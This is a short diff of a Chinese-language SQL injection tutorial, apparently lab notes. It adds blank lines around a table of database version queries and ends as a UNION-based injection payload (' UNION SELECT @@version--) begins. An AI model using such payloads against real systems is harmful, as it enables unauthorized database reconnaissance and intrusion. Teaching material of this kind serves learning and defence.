@@ -183,11 +183,13 @@ carlos~montoya
 ### 查询数据库类型和版本
 你可以通过注入特定提供者的查询来确定数据库类型和版本，看看其中一个是否有效
 以下是一些用于确定某些流行数据库类型数据库版本的查询：
+
 | 数据库类型 | 查询 |
 | --- | --- |
 | Microsoft，MySQL | `SELECT @@version` |
 | Oracle | `SELECT * FROM v$version` |
 | PostgreSQL | `SELECT version()` |
+
 例如UNION，你可以使用以下输入的攻击：
 ```sql
 ' UNION SELECT @@version--
